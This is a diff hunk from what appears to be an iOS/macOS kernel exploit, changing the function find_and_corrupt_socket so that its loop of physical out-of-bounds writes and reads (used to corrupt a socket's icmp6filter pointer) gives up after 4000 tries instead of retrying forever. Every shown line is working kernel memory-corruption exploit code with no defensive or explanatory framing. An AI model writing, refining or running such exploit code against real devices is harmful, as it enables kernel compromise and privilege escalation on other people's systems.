@@ -557,13 +557,17 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		*(uint64_t *)((uintptr_t)writeBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8) = 0;
 
 		printf("[+] Corrupting icmp6filter pointer...\n");
-		while (true) {
+		for (int corruptTry = 0; corruptTry < 4000; corruptTry++) {
 			physical_oob_write_mo(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, writeBuffer);
 			physical_oob_read_mo_with_retry(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
 			uint64_t newIcmp6Filter = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT);
 			if (newIcmp6Filter == inpListNextPointer + OFFSET_ICMP6FILT) {
 				printf("[+] target corrupted: %#llx\n", *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT));
 				break;
+			}
+			if (corruptTry == 3999) {
+				printf("[-] corrupt icmp6filter gave up after %d tries\n", corruptTry + 1);
+				return -1;
 			}
 		}
 		int sock = fileport_makefd((fileport_t)socketPorts[controlSocketIdx].unsignedLongLongValue);
